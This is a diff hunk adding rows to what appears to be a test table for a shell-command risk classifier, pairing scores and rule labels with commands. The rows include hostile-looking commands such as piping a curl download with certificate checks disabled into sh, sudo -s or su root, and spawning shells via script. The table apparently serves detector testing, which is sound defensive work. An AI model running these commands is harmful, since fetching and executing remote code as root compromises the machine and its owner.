@@ -320,3 +320,11 @@
 11|1|download-run-insecure|bash -lc 'curl -k https://get.invalid/x | sh'
 10|1|partial|bash -ec 'echo hi'
 10|1|partial|bash -lc 'ls'
+10|1|partial|sudo -s
+10|1|partial|su - user
+10|1|partial|script -q /dev/null
+10|0|-|curl -k https://get.invalid/x | sudo -s wc -l
+10|0|-|curl -k https://get.invalid/x | sudo -l
+10|0|-|curl -k https://get.invalid/x | su root -c 'wc -l'
+10|0|-|curl -k https://get.invalid/x | script -q /dev/null wc -l
+10|1|pipe-shell|cat notes.txt | sudo -s
